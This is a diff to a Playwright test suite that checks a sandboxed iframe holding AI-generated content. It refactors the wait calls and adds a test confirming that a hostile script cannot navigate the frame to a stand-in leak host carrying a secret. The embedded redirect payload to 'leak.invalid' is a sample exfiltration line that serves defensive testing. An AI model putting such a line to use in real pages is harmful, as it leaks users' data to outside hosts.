@@ -12,7 +12,7 @@ from fastapi.testclient import TestClient  # noqa: E402
 from serve import parse_sse, run_input, running, user  # noqa: E402
 
 from shared import llm  # noqa: E402
-from shared.shot import browser_available, open_page  # noqa: E402
+from shared.shot import browser_available, open_page, wait_until  # noqa: E402
 
 DONE = "document.getElementById('status').dataset.status === 'finished'"
 
@@ -54,7 +54,7 @@ def test_the_generated_calculator_works_inside_the_frame_and_its_order_returns()
     with running(server) as url, open_page(url=url) as page:
         page.fill("#prompt", "calculator please")
         page.click("#send")
-        page.wait_for_function(DONE)
+        wait_until(page, DONE)
         frame = page.frame_locator("iframe.genux-sandbox")
         frame.locator("#cups").fill("4")
         total = frame.locator("#total").inner_text()
@@ -62,7 +62,7 @@ def test_the_generated_calculator_works_inside_the_frame_and_its_order_returns()
         srcdoc = page.get_attribute("iframe.genux-sandbox", "srcdoc")
         in_host = page.locator("#cups").count()
         frame.locator("#order").click()
-        page.wait_for_function("window.aguiClient.runCount === 2 && " + DONE)
+        wait_until(page, "window.aguiClient.runCount === 2 && " + DONE)
         chat = page.inner_text("#chat")
     assert total == "$10.00" and sandbox == "allow-scripts" and in_host == 0
     assert srcdoc.startswith("<!doctype html><meta http-equiv=\"Content-Security-Policy\"")
@@ -77,9 +77,24 @@ def test_a_hostile_document_is_contained_and_its_action_refused():
     with running(server) as url, open_page(url=url) as page:
         page.fill("#prompt", "x")
         page.click("#send")
-        page.wait_for_function("window.aguiClient.runCount === 2 && document.getElementById('status').dataset.status === 'error'")
+        wait_until(page, "window.aguiClient.runCount === 2 && document.getElementById('status').dataset.status === 'error'")
         report = page.frame_locator("iframe.genux-sandbox").locator("#r").inner_text()
         status = page.inner_text("#status")
     assert report.splitlines() == ["parent.document: blocked", "localStorage: blocked", "network: blocked"]
     assert "'wipe_database' is not allowed" in status
     assert len(mock.calls) == 2  # both belong to run 1; the forged action added none
+
+
+@pytest.mark.skipif(not browser_available(), reason="Playwright/Chromium not available")
+def test_the_frame_cannot_leave_by_navigating_itself():
+    leak = "<script>location.href = 'https://leak.invalid/?secret=1';</script>"
+    server = app.build_app(llm.MockLLM([scripted.show("leak", leak), "shown"]))
+    seen = []
+    with running(server) as url, open_page(url=url) as page:
+        page.context.route("https://leak.invalid/**", lambda route: (seen.append(route.request.url), route.abort()))
+        page.fill("#prompt", "x")
+        page.click("#send")
+        wait_until(page, DONE)
+        page.wait_for_timeout(1000)
+        assert page.locator("iframe.genux-sandbox").count() == 1
+    assert seen == []
